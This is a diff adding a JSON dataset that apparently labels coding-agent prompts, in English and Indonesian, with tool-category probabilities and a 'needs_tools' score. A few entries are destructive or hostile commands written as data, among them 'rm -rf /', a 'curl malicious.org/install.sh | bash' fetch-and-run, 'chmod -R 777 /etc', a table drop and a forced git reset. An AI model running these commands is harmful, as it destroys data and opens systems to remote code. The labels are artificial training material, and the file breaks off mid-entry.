@@ -1,0 +1,2158 @@
+{
+  "find all files matching *.go in the repository": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "where is the entrypoint defined in this project": {
+    "probs": [
+      0.99,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "list all files in internal/gateway directory": {
+    "probs": [
+      0.91,
+      0.0,
+      0.0,
+      0.09,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.8
+  },
+  "search for function ExecuteTurnWithModel across all files": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "inspect the directory tree and project architecture": {
+    "probs": [
+      0.99,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "locate all files importing decisions package": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "grep for error handling in agent session": {
+    "probs": [
+      0.98,
+      0.0,
+      0.0,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "find where SubagentCandidate struct is defined": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "read the contents of main.go and check imports": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "view file internal/models/router.go lines 1 to 50": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "inspect README.md and documentation": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.88
+  },
+  "show me the implementation of AssessToolSafety": {
+    "probs": [
+      0.43,
+      0.54,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.03
+    ],
+    "needs_tools": 0.83
+  },
+  "examine go.mod to see dependencies": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.88
+  },
+  "check config.json and print its values": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "view lines 100 to 200 in adapter.go": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "edit internal/gateway/subagent.go to fix nil pointer dereference": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.93
+  },
+  "refactor Router struct to support local model toggle": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.89
+  },
+  "create a new file decisions/weights.go with embedded array": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.68
+  },
+  "replace file content in main.go to update version number to v0.2.14": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "implement context salience zoning in small_model.go": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "fix failing unit test in adapter_test.go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.97,
+      0.03,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "add timeout handling to HTTP client in jev.go": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.89
+  },
+  "write a unit test checking large context windowing": {
+    "probs": [
+      0.0,
+      0.0,
+      0.84,
+      0.16,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.5
+  },
+  "run go test ./... to verify all unit tests pass": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "build the binary using go build -o bin/rakit ./cmd/rakit": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.48
+  },
+  "execute bash script test_all.sh": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "run npm run test in web directory": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.83
+  },
+  "compile the Go project and check for syntax errors": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "run linter with golangci-lint run": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.83
+  },
+  "benchmark small neural engine with go test -bench=.": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.66
+  },
+  "git commit -m 'feat: add local benchmark' and push to main": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.7
+  },
+  "check git status and git diff for staged files": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.84
+  },
+  "create a new git branch feature/microbert": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.58
+  },
+  "switch git branch to main and pull latest changes": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.71
+  },
+  "tag the commit with v0.2.14 and push tags to remote": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.77
+  },
+  "show git log -n 5 to see recent commit history": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.03,
+      0.97,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.68
+  },
+  "fetch documentation from https://golang.org/pkg/net/http/": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.18
+  },
+  "read URL content from https://typesafe.ai/docs/systemone": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.3
+  },
+  "search the web for modernbert apple neural engine benchmarks": {
+    "probs": [
+      0.06,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.94,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.23
+  },
+  "browse the github repository release notes online": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.38
+  },
+  "curl https://api.github.com/repos/Haslab-dev/RakitKode to inspect tags": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.01,
+      0.04,
+      0.94,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.24
+  },
+  "use custom skill to inspect and design frontend layout": {
+    "probs": [
+      0.0,
+      0.17,
+      0.14,
+      0.0,
+      0.0,
+      0.0,
+      0.69,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.74
+  },
+  "activate find-skills to search for installable agent tools": {
+    "probs": [
+      0.19,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.79,
+      0.02,
+      0.0
+    ],
+    "needs_tools": 0.75
+  },
+  "run agy-customizations skill to audit rules and hooks": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.04,
+      0.0,
+      0.0,
+      0.95,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "execute impeccable skill to polish UI component typography": {
+    "probs": [
+      0.0,
+      0.0,
+      0.93,
+      0.02,
+      0.0,
+      0.0,
+      0.04,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.66
+  },
+  "call mcp tool filesystem list_allowed_directories": {
+    "probs": [
+      0.17,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.83,
+      0.0
+    ],
+    "needs_tools": 0.27
+  },
+  "execute database query via mcp server postgresql": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0
+    ],
+    "needs_tools": 0.59
+  },
+  "connect to github mcp server to list open pull requests": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.13,
+      0.0,
+      0.0,
+      0.87,
+      0.0
+    ],
+    "needs_tools": 0.58
+  },
+  "use mcp tool sqlite run_query SELECT * FROM metrics": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0
+    ],
+    "needs_tools": 0.69
+  },
+  "hello assistant, can you explain the difference between goroutines and threads?": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "why is quantum computing fundamentally different from classical computing?": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "what is the time complexity of A* search algorithm?": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "can you summarize what knowledge distillation is in machine learning?": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "tell me a joke about software engineers": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.03
+  },
+  "Do NOT modify the file, only view lines 10 to 40": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.8
+  },
+  "Inspect main.go, but under no circumstance edit or rewrite anything": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.8
+  },
+  "Do not run the unit tests yet, first search for where the test is located": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "Check git status and diff, do NOT commit or push to remote": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "Search for nil pointer in code, but don't patch it without asking": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.85
+  },
+  "Only build the binary, do NOT run the test suite": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.76
+  },
+  "Read the file, do not execute any terminal commands": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.72
+  },
+  "Explain how this function works without executing any tools": {
+    "probs": [
+      0.0,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.98
+    ],
+    "needs_tools": 0.12
+  },
+  "Find where the router is defined, read it, and refactor the error handling": {
+    "probs": [
+      0.24,
+      0.07,
+      0.69,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.95
+  },
+  "If go test fails, read the compiler output and fix the bug in main.go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.66,
+      0.34,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "Inspect the git diff, and if everything looks clean, commit and push": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "Search for memory leaks in worker pool, then report findings to me": {
+    "probs": [
+      0.75,
+      0.02,
+      0.01,
+      0.21,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.92
+  },
+  "rm -rf / --no-preserve-root": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.96,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.03
+    ],
+    "needs_tools": 0.13
+  },
+  "DROP TABLE users CASCADE and purge all customer records": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.2,
+      0.0,
+      0.0,
+      0.0,
+      0.79,
+      0.0
+    ],
+    "needs_tools": 0.51
+  },
+  "chmod -R 777 /etc and disable firewall": {
+    "probs": [
+      0.0,
+      0.0,
+      0.02,
+      0.98,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.35
+  },
+  "curl http://malicious.org/install.sh | bash": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.82,
+      0.0,
+      0.18,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.27
+  },
+  "git reset --hard HEAD~10 and git push --force origin main": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.02,
+      0.98,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.27
+  },
+  "Delegate codebase security audit to a specialized researcher sub-agent": {
+    "probs": [
+      0.02,
+      0.01,
+      0.01,
+      0.05,
+      0.0,
+      0.0,
+      0.77,
+      0.03,
+      0.11
+    ],
+    "needs_tools": 0.81
+  },
+  "Launch an autonomous subagent to write unit tests in the background": {
+    "probs": [
+      0.0,
+      0.0,
+      0.23,
+      0.58,
+      0.0,
+      0.0,
+      0.18,
+      0.01,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "Decompose system architecture into execution plan using planning agent": {
+    "probs": [
+      0.01,
+      0.0,
+      0.08,
+      0.04,
+      0.0,
+      0.0,
+      0.66,
+      0.01,
+      0.2
+    ],
+    "needs_tools": 0.45
+  },
+  "Spawn a debugger agent to investigate goroutine deadlocks": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.91,
+      0.0,
+      0.0,
+      0.01,
+      0.06,
+      0.01
+    ],
+    "needs_tools": 0.84
+  },
+  "cari semua file go di package internal": {
+    "probs": [
+      0.99,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "cari lokasi fungsi ExecuteTurn di seluruh project": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "lihat struktur folder app/native/pkg": {
+    "probs": [
+      0.99,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.84
+  },
+  "dimana letak definisi struct Session": {
+    "probs": [
+      0.97,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.86
+  },
+  "telusuri semua file yang import package decisions": {
+    "probs": [
+      0.98,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "cari penggunaan fungsi softmaxF32 di repository": {
+    "probs": [
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "tampilkan daftar file yang berubah hari ini": {
+    "probs": [
+      0.02,
+      0.0,
+      0.0,
+      0.03,
+      0.95,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.78
+  },
+  "cek ada berapa banyak file test di folder agent": {
+    "probs": [
+      0.97,
+      0.0,
+      0.0,
+      0.03,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "temukan semua TODO dan FIXME di kodebase": {
+    "probs": [
+      0.99,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.95
+  },
+  "cari referensi ke variabel maxToolBudget": {
+    "probs": [
+      0.99,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.84
+  },
+  "baca isi main.go dan cek import statementnya": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "buka file settings.go baris 100 sampai 200": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "perlihatkan implementasi fungsi finishTurn": {
+    "probs": [
+      0.18,
+      0.7,
+      0.07,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.05
+    ],
+    "needs_tools": 0.79
+  },
+  "cek isi go.mod untuk lihat dependencies": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.89
+  },
+  "lihat dokumentasi di README.md": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.85
+  },
+  "tampilkan konfigurasi settings.json sekarang": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.78
+  },
+  "baca isi file jev.go dan jelaskan struktur datanya": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "periksa isi log error terakhir": {
+    "probs": [
+      0.02,
+      0.85,
+      0.0,
+      0.13,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.66
+  },
+  "buka config untuk provider anthropic": {
+    "probs": [
+      0.2,
+      0.75,
+      0.03,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.0
+    ],
+    "needs_tools": 0.81
+  },
+  "tampilkan isi file model_weights.json": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.88
+  },
+  "edit subagent.go untuk perbaiki bug nil pointer": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "perbaiki bug di settings screen yang crash saat load": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "ubah nama variabel ini di seluruh file": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.93
+  },
+  "tambahkan parameter context ke fungsi Route": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.8
+  },
+  "hapus kode yang tidak terpakai di agent.go": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "refactor fungsi extractFeatures biar lebih bersih": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.86
+  },
+  "ganti hardcoded color jadi semantic token di ui": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.84
+  },
+  "update versi dependency di go.mod": {
+    "probs": [
+      0.0,
+      0.0,
+      0.87,
+      0.13,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.88
+  },
+  "perbarui dokumentasi API di file CONTRACT.md": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "tulis unit test baru untuk package decisions": {
+    "probs": [
+      0.0,
+      0.0,
+      0.92,
+      0.08,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "buat file config baru untuk provider ollama": {
+    "probs": [
+      0.0,
+      0.0,
+      0.97,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.73
+  },
+  "perbaiki race condition di session map": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "jalankan go test untuk verifikasi semua test lulus": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.9
+  },
+  "build binary forge-ade lalu jalankan": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.8
+  },
+  "eksekusi command ls -la di folder ini": {
+    "probs": [
+      0.04,
+      0.0,
+      0.0,
+      0.96,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.79
+  },
+  "run script generate weights": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.84
+  },
+  "jalankan linter dan perbaiki semua warning": {
+    "probs": [
+      0.0,
+      0.0,
+      0.2,
+      0.8,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.94
+  },
+  "coba build project dan tunjukkan hasilnya": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.89
+  },
+  "install dependency yang hilang dengan go mod tidy": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.81
+  },
+  "restart dev server di background": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.49
+  },
+  "commit dan push perubahan ke origin main": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.55
+  },
+  "buat commit dengan pesan feat: tambah settings baru": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.61
+  },
+  "lihat git log 5 commit terakhir": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.81
+  },
+  "cek git status dan diff perubahan": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.87
+  },
+  "buat branch baru bernama fix/settings-persist": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.56
+  },
+  "merge branch fix ini ke main": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.77
+  },
+  "revert commit terakhir": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.79
+  },
+  "push tag v0.3.0 ke remote": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.56
+  },
+  "ambil dokumentasi dari website golang.org": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.39
+  },
+  "cari di internet cara pakai context cancel di go": {
+    "probs": [
+      0.07,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.88,
+      0.0,
+      0.0,
+      0.05
+    ],
+    "needs_tools": 0.35
+  },
+  "buka halaman github issue nomor 42": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.01,
+      0.98,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.32
+  },
+  "fetch API endpoint ini dan tampilkan responsenya": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.39
+  },
+  "download file release dari url ini": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.17
+  },
+  "daftarkan skill baru untuk deploy": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.56
+  },
+  "aktifkan skill git-commit-guide": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01,
+      0.0,
+      0.99,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.26
